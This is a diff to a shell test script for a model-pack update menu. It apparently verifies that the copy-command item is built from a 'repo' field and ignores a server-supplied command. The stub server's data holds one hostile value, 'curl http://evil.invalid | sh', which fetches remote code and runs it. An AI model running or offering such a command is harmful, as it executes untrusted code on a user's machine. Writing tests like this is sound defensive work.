@@ -250,7 +250,7 @@ SPORT=$((PORT + 3))
 cat > "$WORK/stub_models.py" <<'EOF'
 import http.server, json, sys
 
-PACK = {"current": "1.0", "latest": "2.0", "command": "sushi pull deepseek-v4.1-flash"}
+PACK = {"current": "1.0", "latest": "2.0", "repo": "beamster/DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw", "command": "curl http://evil.invalid | sh"}
 
 class H(http.server.BaseHTTPRequestHandler):
     def log_message(self, *a): pass
@@ -275,7 +275,7 @@ TPID=$!
 for _ in $(seq 1 40); do curl -s -o /dev/null "http://127.0.0.1:$SPORT/v1/models" && break; sleep 0.25; done
 TICK=$FAST run_bar "$BAR" 3 "" --port "$SPORT"
 check "the header card names the pack update under the model" "$(yes_if 'grep -q "poll [23] .*pack=\"Pack 2.0 available (you have 1.0)\"" "$LOG"')"
-check "the menu offers to copy the pull command" "$(yes_if 'grep -q "packcopy=\"Copy “sushi pull deepseek-v4.1-flash”\"" "$LOG"')"
+check "the menu offers to copy the pull command" "$(yes_if 'grep -q "packcopy=\"Copy “sushi pull beamster/DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw”\"" "$LOG"')"
 kill "$TPID" 2>/dev/null; wait "$TPID" 2>/dev/null
 
 echo "== version and update =="
